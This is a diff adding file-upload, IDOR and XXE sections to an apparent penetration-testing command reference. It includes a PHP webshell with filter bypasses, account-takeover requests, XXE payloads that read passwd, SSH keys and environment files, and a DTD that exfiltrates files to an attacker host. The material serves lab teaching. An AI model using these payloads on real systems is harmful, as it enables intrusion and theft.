@@ -15888,6 +15888,1136 @@
    "commandCount": 6
   },
   {
+   "slug": "file-upload",
+   "title": "File Upload — Complete Command Reference",
+   "navTitle": "",
+   "icon": "📤",
+   "sector": "web",
+   "group": "web",
+   "groupLabel": "Web Attacks",
+   "kind": "web",
+   "order": 60,
+   "reviewed": "2026-12-05",
+   "tags": [
+    "upload"
+   ],
+   "description": "an upload form that trusts the filename is a direct path to code execution. The bug is not \"I can upload a file\" — it is \"the server stores my file where the web server will execute it\". Work through the upload control in order: where the file lands, what the name becomes, what type it claims to be, and what the server actually validates. One broken check is enough.",
+   "intro": [],
+   "sections": [
+    {
+     "id": "file-upload-detect-the-upload-surface",
+     "title": "Detect the upload surface",
+     "rawTitle": "Detect the upload surface",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "file-upload-01",
+       "n": "01",
+       "title": "Find and fingerprint the form",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "ffuf -u \"http://<TARGET_IP>/FUZZ\" -w <WORDLIST> -mr \"type=[\\\"']file[\\\"']\"\ncurl -sS \"http://<TARGET_IP>/<PATH>\" | grep -iE \"form|input|upload|enctype\"\ncurl -sS -I -X OPTIONS \"http://<TARGET_IP>/<PATH>\""
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "a `multipart/form-data` form, an `input type=\"file\"`, and the allowed methods on the endpoint.",
+        "decision": "an upload field exists → Step 02. The endpoint also accepts `PUT` → test raw-body upload as well as the form.",
+        "next": "Step 02.",
+        "mistake": "testing only the visible form. Upload fields also live in profile avatars, support tickets, importers, and API endpoints found in JavaScript.",
+        "evidence": "the endpoint, the field name, and the accepted methods."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "upload",
+       "tags": [
+        "upload"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "file-upload-baseline",
+     "title": "Baseline",
+     "rawTitle": "Baseline",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "file-upload-02",
+       "n": "02",
+       "title": "Upload a harmless file and find it",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "echo \"upload baseline\" > test.txt\ncurl -sS -X POST \"http://<TARGET_IP>/<PATH>\" -F \"uploadFile=@test.txt;type=text/plain\" -F \"submit=Upload\"\ncurl -sS -I \"http://<TARGET_IP>/uploads/test.txt\"\ncurl -sS \"http://<TARGET_IP>/uploads/test.txt\""
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "a success message, a returned path, or the file served from a predictable directory.",
+        "decision": "the file is retrievable → Step 03. Upload succeeds but the path is hidden → read the response JSON, source, or `Location` header; try `/uploads/`, `/files/`, `/images/`.",
+        "next": "Step 03.",
+        "mistake": "assuming the file is stored under the same directory as the form. The response often leaks the real path; if not, fuzz for it.",
+        "evidence": "the uploaded name, the stored path, and the retrieval URL."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "upload",
+       "tags": [
+        "upload"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "file-upload-exploit",
+     "title": "Exploit",
+     "rawTitle": "Exploit",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "file-upload-03",
+       "n": "03",
+       "title": "Test the extension filter",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "for ext in php php5 phtml phar php7 php8 pHp; do echo \"<?php system(\\$_GET['cmd']); ?>\" > \"shell.$ext\"; curl -sS -o /dev/null -w \"$ext %{http_code}\\n\" -X POST \"http://<TARGET_IP>/<PATH>\" -F \"uploadFile=@shell.$ext\"; done\ncurl -sS \"http://<TARGET_IP>/uploads/shell.phtml?cmd=id\"\ncurl -sS \"http://<TARGET_IP>/uploads/shell.php?cmd=id\""
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "an accepted extension and `uid=` when you request the file with `?cmd=id`.",
+        "decision": "the file executes → you have RCE; capture proof and go to Step 06. The file uploads but downloads as source → the extension is not mapped to PHP; try another handler extension in Step 04.",
+        "next": "Step 04 or Step 06.",
+        "mistake": "deleting the test file before checking every extension. Keep a table of extension → accepted → executed.",
+        "evidence": "the accepted extension, the URL, and the command output."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "upload",
+       "tags": [
+        "upload"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "file-upload-04",
+       "n": "04",
+       "title": "Bypass content-type and magic-byte checks",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "curl -sS -X POST \"http://<TARGET_IP>/<PATH>\" -F \"uploadFile=@shell.php;type=image/gif\"\nprintf 'GIF89a;<?php system($_GET[\"cmd\"]); ?>' > shell.gif.php\ncurl -sS -X POST \"http://<TARGET_IP>/<PATH>\" -F \"uploadFile=@shell.gif.php;type=image/gif\"\ncurl -sS \"http://<TARGET_IP>/uploads/shell.gif.php?cmd=id\""
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "acceptance after a fake `Content-Type`, and execution of a polyglot that starts with a valid image header.",
+        "decision": "either bypass works → Step 05 to fix the filename, then execute. Both blocked → the server checks real content; a valid image with an embedded payload or an SVG may still pass.",
+        "next": "Step 05.",
+        "mistake": "believing the `Content-Type` check is real. It is client-supplied; the server must inspect the bytes, and many do not.",
+        "evidence": "the request headers, the accepted file, and the execution result."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "upload",
+       "tags": [
+        "upload"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "file-upload-05",
+       "n": "05",
+       "title": "Bypass the filename and path filter",
+       "priority": "Conditional",
+       "priorityRaw": "Conditional",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "curl -sS -X POST \"http://<TARGET_IP>/<PATH>\" -F \"uploadFile=@shell.php;filename=shell.php.jpg\"\ncurl -sS -X POST \"http://<TARGET_IP>/<PATH>\" -F \"uploadFile=@shell.php;filename=shell.pHp\"\ncurl -sS -X POST \"http://<TARGET_IP>/<PATH>\" -F \"uploadFile=@shell.php;filename=../../shell.php\"\ncurl -sS -X POST \"http://<TARGET_IP>/<PATH>\" -F \"uploadFile=@shell.php;filename=shell.php%00.jpg\"\ncurl -sS -X POST \"http://<TARGET_IP>/<PATH>\" -F \"uploadFile=@.htaccess\""
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "a stored filename that keeps a `.php` handler despite the check, or a path that escapes the upload directory.",
+        "decision": "one variant lands in an executable location → Step 06. The name is rewritten safely → stop and report the validation as working.",
+        "next": "Step 06.",
+        "mistake": "using a null byte against a modern runtime. PHP 5.3+ and most current stacks reject it; try double extensions and case variation first.",
+        "evidence": "the submitted filename, the stored filename, and the final path."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "upload",
+       "tags": [
+        "upload"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "file-upload-06",
+       "n": "06",
+       "title": "Execute and prove impact",
+       "priority": "Advanced",
+       "priorityRaw": "Advanced",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "curl -sS \"http://<TARGET_IP>/uploads/shell.php?cmd=id\"\ncurl -sS \"http://<TARGET_IP>/uploads/shell.php?cmd=uname%20-a\"\ncurl -sS \"http://<TARGET_IP>/uploads/shell.php?cmd=cat%20/etc/passwd\""
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "prereqs": "an uploaded file in an executable location. Only use a harmless command; this is code execution on the target.",
+        "lookFor": "`uid=` and command output that matches the target OS.",
+        "decision": "execution confirmed → enumerate locally and remove the shell when done. No execution but the file is served → the impact is stored content (XSS, phishing) or a file-read primitive, not RCE.",
+        "next": "Linux privilege escalation or the relevant service page.",
+        "mistake": "leaving the webshell in place. Record the path, capture output, and delete it if the scope allows.",
+        "evidence": "the upload request, the file URL, the command output, and the cleanup."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "upload",
+       "tags": [
+        "upload"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "file-upload-decision-tree",
+     "title": "Decision tree",
+     "rawTitle": "Decision tree",
+     "blocks": [
+      {
+       "type": "table",
+       "headers": [
+        "Finding",
+        "Do this",
+        "Do not"
+       ],
+       "rows": [
+        [
+         "Upload field found",
+         "Baseline a text file (Step 02)",
+         "Assume RCE"
+        ],
+        [
+         "File retrievable",
+         "Try PHP extensions (Step 03)",
+         "Stop at a successful upload"
+        ],
+        [
+         "Uploaded file shows source",
+         "Try another handler (Step 04)",
+         "Call it RCE"
+        ],
+        [
+         "Extension filtered",
+         "Content-type or polyglot (Step 04)",
+         "Delete evidence"
+        ],
+        [
+         "Name rewritten",
+         "Path or double extension (Step 05)",
+         "Keep guessing blindly"
+        ],
+        [
+         "Execution works",
+         "Prove `id`, then clean up (Step 06)",
+         "Leave the shell online"
+        ]
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "file-upload-troubleshooting",
+     "title": "Troubleshooting",
+     "rawTitle": "Troubleshooting",
+     "blocks": [
+      {
+       "type": "table",
+       "headers": [
+        "Symptom",
+        "Cause",
+        "Fix"
+       ],
+       "rows": [
+        [
+         "`File type not allowed`",
+         "Extension or MIME check",
+         "Try an allowed extension and magic bytes"
+        ],
+        [
+         "Upload succeeds, 404 on retrieve",
+         "Stored outside the webroot",
+         "Find the path in the response or source"
+        ],
+        [
+         "File downloads as text",
+         "Extension not handled",
+         "Try `phtml`, `phar`, or a config file"
+        ],
+        [
+         "`403` on the uploaded file",
+         "Execution blocked in the directory",
+         "Try another directory or a `.htaccess` override"
+        ],
+        [
+         "Image upload rejected",
+         "Real content validation",
+         "Use a valid image polyglot"
+        ],
+        [
+         "Shell runs once then 500",
+         "Syntax error in payload",
+         "Test the file locally with `php -l`"
+        ]
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "file-upload-evidence",
+     "title": "Evidence",
+     "rawTitle": "Evidence",
+     "blocks": [
+      {
+       "type": "ul",
+       "items": [
+        "The upload endpoint, field name, and any authentication used.",
+        "The validation that failed (extension, MIME, magic bytes, name, path).",
+        "The stored path and the retrieval URL.",
+        "The command output proving execution.",
+        "Cleanup of the uploaded file."
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "file-upload-references",
+     "title": "References",
+     "rawTitle": "References",
+     "blocks": [
+      {
+       "type": "ul",
+       "items": [
+        "`man curl`, `man ffuf`.",
+        "OWASP file upload cheat sheet:",
+        "PortSwigger file upload:"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "file-upload-verification-note",
+     "title": "Verification note",
+     "rawTitle": "Verification note",
+     "blocks": [
+      {
+       "type": "p",
+       "text": "Commands were adapted from the private lotus-vault field notes and checked against the locally installed `curl`, `php` and `ffuf`. No target was contacted, so every step is **Documented**. Handler mappings and validation behaviour are environment dependent; Step 06 is **Advanced** and leaves a file on the target."
+      }
+     ],
+     "tables": []
+    }
+   ],
+   "stepCount": 6,
+   "commandCount": 6
+  },
+  {
+   "slug": "idor",
+   "title": "IDOR — Insecure Direct Object References",
+   "navTitle": "",
+   "icon": "🔢",
+   "sector": "web",
+   "group": "web",
+   "groupLabel": "Web Attacks",
+   "kind": "web",
+   "order": 70,
+   "reviewed": "2026-12-05",
+   "tags": [
+    "idor"
+   ],
+   "description": "IDOR is a missing ownership check, nothing more. The application authenticates you, then fetches the object you named without asking whether it belongs to you. The work is finding every place an object is named — path segments, query parameters, JSON bodies, hidden fields, cookies — and testing each one against a second account. A single unchecked reference can hand over another user's data or an admin action.",
+   "intro": [],
+   "sections": [
+    {
+     "id": "idor-detect-idor",
+     "title": "Detect IDOR",
+     "rawTitle": "Detect IDOR",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "idor-01",
+       "n": "01",
+       "title": "Map the object references",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "curl -sS -b \"session=<COOKIE_VALUE>\" \"http://<TARGET_IP>/<PATH>\" | grep -Ei \"input|hidden|data-|/api/\"\ncurl -sS \"http://<TARGET_IP>/static/js/app.js\" | grep -Eo \"(/api/[^\\\"']+|id=[0-9]+|uid=[0-9]+|file=[^\\\"']+)\"\ncurl -sS -b \"session=<COOKIE_VALUE>\" \"http://<TARGET_IP>/api/v1/users/1\" | head"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "numeric IDs, UUIDs, filenames, e-mail addresses, and role fields in URLs, JSON, hidden inputs, and JavaScript.",
+        "decision": "any reference that names another object → Step 02. References are opaque tokens → Step 04.",
+        "next": "Step 02.",
+        "mistake": "testing only the visible URL. The same object is often referenced in an AJAX endpoint that the page calls after load.",
+        "evidence": "the endpoint, the parameter, and the object type it names."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "idor",
+       "tags": [
+        "idor"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "idor-02",
+       "n": "02",
+       "title": "Test horizontal access with a second account",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "curl -sS -b \"session=<COOKIE_VALUE>\" \"http://<TARGET_IP>/documents.php?id=102\"\ncurl -sS -b \"session=<COOKIE_VALUE>\" \"http://<TARGET_IP>/api/v1/users/102\"\ncurl -sS -b \"session=<COOKIE_VALUE>\" -o /dev/null -w \"%{http_code} %{size_download}\\n\" \"http://<TARGET_IP>/download.php?file_id=102\""
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "prereqs": "two lab accounts you control. Never test another user's data outside an authorised scope.",
+        "lookFor": "the second account's data returned while your session belongs to the first account.",
+        "decision": "another user's object is returned → confirmed IDOR; capture both accounts as proof. The server returns `403` or an empty object → the check exists on this endpoint; try another reference.",
+        "next": "Step 03.",
+        "mistake": "comparing two responses from the same account. The point is cross-account: user A's cookie, user B's object.",
+        "evidence": "the two accounts, the request, and the other user's data (redacted)."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "idor",
+       "tags": [
+        "idor"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "idor-03",
+       "n": "03",
+       "title": "Test vertical and role parameters",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "curl -sS -b \"session=<COOKIE_VALUE>\" -X POST -d \"role=admin&user_id=45\" \"http://<TARGET_IP>/update_profile.php\"\ncurl -sS -b \"session=<COOKIE_VALUE>\" -X PUT -H \"Content-Type: application/json\" -d '{\"role\":\"admin\",\"is_admin\":true}' \"http://<TARGET_IP>/api/v1/users/1\"\ncurl -sS -b \"session=<COOKIE_VALUE>\" \"http://<TARGET_IP>/admin/users\" -o /dev/null -w \"%{http_code}\\n\""
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "a role change that persists, or an admin page that now returns `200`.",
+        "decision": "the role changes → privilege escalation; go to Step 06. The field is ignored → mass assignment is blocked; keep testing object references.",
+        "next": "Step 06.",
+        "mistake": "assuming a hidden field is validated because it is not in the form. If the API accepts it in the body, the server decides.",
+        "evidence": "the request, the before/after role, and access to the admin function."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "idor",
+       "tags": [
+        "idor"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "idor-04",
+       "n": "04",
+       "title": "Decode structured references",
+       "priority": "Conditional",
+       "priorityRaw": "Conditional",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "echo \"ZmlsZV8xMjMucGRm\" | base64 -d\necho -n \"file_124.pdf\" | base64\necho -n \"file_1.pdf\" | md5sum\nfor i in {1..10}; do h=$(echo -n \"file_$i.pdf\" | md5sum | awk '{print $1}'); printf \"%s \" \"$i\"; curl -sS -o /dev/null -w \"%{http_code} %{size_download}\\n\" \"http://<TARGET_IP>/download.php?filename=$h\"; done"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "base64 that decodes to a filename or ID, an MD5 pattern derived from a predictable name, or a UUID whose version indicates a timestamp.",
+        "decision": "a predictable scheme emerges → Step 05. The reference is a random server-side value → enumeration is not practical; look for a leak elsewhere.",
+        "next": "Step 05.",
+        "mistake": "treating base64 as encryption. It is encoding; decode it, change the value, and re-encode it.",
+        "evidence": "the decoded value, the scheme, and the object it opens."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "idor",
+       "tags": [
+        "idor"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "idor-05",
+       "n": "05",
+       "title": "Enumerate at scale",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "ffuf -w <(seq 1 500) -u \"http://<TARGET_IP>/api/v1/users/FUZZ\" -H \"Cookie: session=<COOKIE_VALUE>\" -mc 200 -fs 42\nffuf -w <(seq 1 500) -u \"http://<TARGET_IP>/download.php?file_id=FUZZ\" -H \"Cookie: session=<COOKIE_VALUE>\" -mc 200 -fs 404\nfor id in $(seq 1 20); do curl -sS -b \"session=<COOKIE_VALUE>\" \"http://<TARGET_IP>/documents.php?id=$id\" | grep -Ei \"owner|filename|invoice|total\"; done"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "a stable response size for \"not found\" and a different size or body for real objects.",
+        "decision": "many objects return → sample a few, prove they belong to other users, and stop before dumping the database. Only your own objects return → the check is per-object; try a different endpoint.",
+        "next": "Step 06.",
+        "mistake": "using `-mc all` and drowning in 403s. Filter by status and baseline size (`-fs`), and throttle to avoid locking accounts.",
+        "evidence": "the wordlist, the filter used, and a handful of cross-account objects."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "idor",
+       "tags": [
+        "idor"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "idor-exploit",
+     "title": "Exploit",
+     "rawTitle": "Exploit",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "idor-06",
+       "n": "06",
+       "title": "Chain the reference into impact",
+       "priority": "Advanced",
+       "priorityRaw": "Advanced",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "curl -sS -b \"session=<COOKIE_VALUE>\" -X POST -H \"Content-Type: application/json\" -d '{\"uid\":1,\"password\":\"<NEW_PASSWORD>\",\"is_admin\":true}' \"http://<TARGET_IP>/change_password.php\"\ncurl -sS -b \"session=<COOKIE_VALUE>\" \"http://<TARGET_IP>/admin/users\"\ncurl -sS -u \"<USERNAME>:<PASSWORD>\" \"http://<TARGET_IP>/api/v1/users/1\""
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "prereqs": "a confirmed reference to another user's object or an admin-only action. This reads or changes another account's data; use lab accounts only.",
+        "lookFor": "a password change on another account, an admin page, or exported data that leads to a login.",
+        "decision": "takeover confirmed → capture proof and log out of any account you modified. Only read access → report the data exposure with scope and count.",
+        "next": "credential reuse or the relevant service page.",
+        "mistake": "changing an admin password on a shared lab and locking everyone out. Use a throwaway account, or stop at read access.",
+        "evidence": "the reference, the action, the before/after state, and the cleanup."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "idor",
+       "tags": [
+        "idor"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "idor-decision-tree",
+     "title": "Decision tree",
+     "rawTitle": "Decision tree",
+     "blocks": [
+      {
+       "type": "table",
+       "headers": [
+        "Finding",
+        "Do this",
+        "Do not"
+       ],
+       "rows": [
+        [
+         "Numeric object IDs",
+         "Cross-account test (Step 02)",
+         "Test only your own account"
+        ],
+        [
+         "Base64 reference",
+         "Decode, edit, re-encode (Step 04)",
+         "Treat it as encrypted"
+        ],
+        [
+         "`403` on one endpoint",
+         "Try another reference (Step 01)",
+         "Declare the app secure"
+        ],
+        [
+         "Role field accepted",
+         "Check for escalation (Step 03)",
+         "Assume it is ignored"
+        ],
+        [
+         "Predictable hash",
+         "Enumerate a sample (Step 05)",
+         "Dump every object"
+        ],
+        [
+         "Read access to PII",
+         "Report scope and stop",
+         "Exfiltrate the whole table"
+        ]
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "idor-troubleshooting",
+     "title": "Troubleshooting",
+     "rawTitle": "Troubleshooting",
+     "blocks": [
+      {
+       "type": "table",
+       "headers": [
+        "Symptom",
+        "Cause",
+        "Fix"
+       ],
+       "rows": [
+        [
+         "`403` for every object",
+         "Ownership check works",
+         "Try a different endpoint or verb"
+        ],
+        [
+         "Same page for every ID",
+         "App renders a generic error",
+         "Compare status and size, not HTML"
+        ],
+        [
+         "`401` after replay",
+         "Session is bound to IP or expired",
+         "Refresh the cookie from the browser"
+        ],
+        [
+         "Enumeration returns nothing",
+         "IDs are random UUIDs",
+         "Look for a leak in JS or an API response"
+        ],
+        [
+         "Role change ignored",
+         "Server-side allowlist",
+         "Test object references instead"
+        ],
+        [
+         "Account locked",
+         "Too many requests",
+         "Slow down and use a single account"
+        ]
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "idor-evidence",
+     "title": "Evidence",
+     "rawTitle": "Evidence",
+     "blocks": [
+      {
+       "type": "ul",
+       "items": [
+        "The endpoint, parameter, and object type.",
+        "The two accounts used and the cross-account response.",
+        "The decoded reference scheme, if encoded.",
+        "The impact: data exposed, role changed, or account taken over.",
+        "Cleanup of any change you made."
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "idor-references",
+     "title": "References",
+     "rawTitle": "References",
+     "blocks": [
+      {
+       "type": "ul",
+       "items": [
+        "`man curl`, `man ffuf`.",
+        "OWASP IDOR:",
+        "PortSwigger access control:"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "idor-verification-note",
+     "title": "Verification note",
+     "rawTitle": "Verification note",
+     "blocks": [
+      {
+       "type": "p",
+       "text": "Commands were adapted from the private lotus-vault field notes and checked against the locally installed `curl` and `ffuf`. No target was contacted, so every step is **Documented**. Reference schemes and authorization behaviour are application specific; Step 06 is **Advanced** and changes another account's state."
+      }
+     ],
+     "tables": []
+    }
+   ],
+   "stepCount": 6,
+   "commandCount": 6
+  },
+  {
+   "slug": "xxe",
+   "title": "XXE — XML External Entity Injection",
+   "navTitle": "",
+   "icon": "📜",
+   "sector": "web",
+   "group": "web",
+   "groupLabel": "Web Attacks",
+   "kind": "web",
+   "order": 80,
+   "reviewed": "2026-12-05",
+   "tags": [
+    "xxe"
+   ],
+   "description": "XXE is an XML parser doing what it was told: resolving an external entity. When the application accepts XML and the parser allows `SYSTEM`, you can read local files, make the server fetch internal URLs, or push data out through a DTD you host. The parser config decides everything — the payload just proves which behaviour is enabled.",
+   "intro": [],
+   "sections": [
+    {
+     "id": "xxe-detect-xxe",
+     "title": "Detect XXE",
+     "rawTitle": "Detect XXE",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "xxe-01",
+       "n": "01",
+       "title": "Confirm entity expansion",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "curl -sS -X POST \"http://<TARGET_IP>/<PATH>\" -H \"Content-Type: application/xml\" -d '<?xml version=\"1.0\"?><!DOCTYPE root [<!ENTITY test \"ENTITY_PING\">]><root>&test;</root>'\ncurl -sS -X POST \"http://<TARGET_IP>/<PATH>\" -H \"Content-Type: application/xml\" -d '<?xml version=\"1.0\"?><!DOCTYPE root [<!ENTITY test \"ENTITY_PING\">]><root><name>&test;</name></root>'"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "`ENTITY_PING` in the response where the entity was referenced.",
+        "decision": "the entity expands → Step 02. The value is rejected or stripped → the parser disabled entities; try an `XInclude` payload or move on.",
+        "next": "Step 02.",
+        "mistake": "sending XML to a JSON endpoint without changing `Content-Type`. Many frameworks only route to the XML parser when the header says XML.",
+        "evidence": "the request, the content type, and the expanded value."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "xxe",
+       "tags": [
+        "xxe"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "xxe-exploit",
+     "title": "Exploit",
+     "rawTitle": "Exploit",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "xxe-02",
+       "n": "02",
+       "title": "Read a local file",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "curl -sS -X POST \"http://<TARGET_IP>/<PATH>\" -H \"Content-Type: application/xml\" -d '<?xml version=\"1.0\"?><!DOCTYPE root [<!ENTITY xxe SYSTEM \"file:///etc/passwd\">]><root>&xxe;</root>'\ncurl -sS -X POST \"http://<TARGET_IP>/<PATH>\" -H \"Content-Type: application/xml\" -d '<?xml version=\"1.0\"?><!DOCTYPE root [<!ENTITY xxe SYSTEM \"file:///C:/Windows/win.ini\">]><root>&xxe;</root>'"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "`root:x:0:0` or Windows INI content inside the response.",
+        "decision": "the file reads → Step 03 for source and secrets. The response is empty or errors → the entity is resolved but not reflected; Step 04 for out-of-band.",
+        "next": "Step 03 or Step 04.",
+        "mistake": "assuming `/etc/passwd` is the goal. It is the proof; the value is in application configs, keys, and cloud metadata.",
+        "evidence": "the file path and the returned content."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "xxe",
+       "tags": [
+        "xxe"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "xxe-03",
+       "n": "03",
+       "title": "Read source and configuration",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "curl -sS -X POST \"http://<TARGET_IP>/<PATH>\" -H \"Content-Type: application/xml\" -d '<?xml version=\"1.0\"?><!DOCTYPE root [<!ENTITY xxe SYSTEM \"php://filter/convert.base64-encode/resource=<FILE>\">]><root>&xxe;</root>' | grep -oE '[A-Za-z0-9+/=]{40,}' | base64 -d\ncurl -sS -X POST \"http://<TARGET_IP>/<PATH>\" -H \"Content-Type: application/xml\" -d '<?xml version=\"1.0\"?><!DOCTYPE root [<!ENTITY xxe SYSTEM \"file:///home/<USERNAME>/.ssh/id_rsa\">]><root>&xxe;</root>'\ncurl -sS -X POST \"http://<TARGET_IP>/<PATH>\" -H \"Content-Type: application/xml\" -d '<?xml version=\"1.0\"?><!DOCTYPE root [<!ENTITY xxe SYSTEM \"file:///proc/self/environ\">]><root>&xxe;</root>'"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "base64 that decodes to PHP or config source, private keys, and environment variables with credentials.",
+        "decision": "source reads → look for database credentials and new endpoints. A key reads → use it. Nothing readable → Step 04 for blind exfiltration.",
+        "next": "Step 04 or credential reuse.",
+        "mistake": "reading a PHP file without the base64 filter. Raw `<?php` breaks the XML parse; the filter encodes it first.",
+        "evidence": "the file path, the decoded source, and the secret found (redacted)."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "xxe",
+       "tags": [
+        "xxe"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "xxe-04",
+       "n": "04",
+       "title": "Exfiltrate blind with an external DTD",
+       "priority": "Conditional",
+       "priorityRaw": "Conditional",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "cat > evil.dtd <<'EOF'\n<!ENTITY % file SYSTEM \"file:///etc/passwd\">\n<!ENTITY % eval \"<!ENTITY &#x25; exfil SYSTEM 'http://<ATTACKER_IP>/?x=%file;'>\">\n%eval;\n%exfil;\nEOF\npython3 -m http.server 80"
+        },
+        {
+         "lang": "bash",
+         "code": "curl -sS -X POST \"http://<TARGET_IP>/<PATH>\" -H \"Content-Type: application/xml\" -d '<?xml version=\"1.0\"?><!DOCTYPE root [<!ENTITY % ext SYSTEM \"http://<ATTACKER_IP>/evil.dtd\"> %ext;]><root>test</root>'"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "prereqs": "the target can reach your HTTP server. This sends target file content to your host; use an authorised lab only.",
+        "lookFor": "a request in your HTTP log whose query string contains the file contents.",
+        "decision": "the callback carries data → exfiltrate the files you need and stop. A callback arrives with no data → the parser blocks parameter entities; use an error-based DTD or Step 05.",
+        "next": "evidence capture.",
+        "mistake": "putting the file entity directly in the request body when the response is not reflected. Blind XXE needs an external DTD and a parameter entity.",
+        "evidence": "the DTD, the callback URL, and the exfiltrated content."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "xxe",
+       "tags": [
+        "xxe"
+       ]
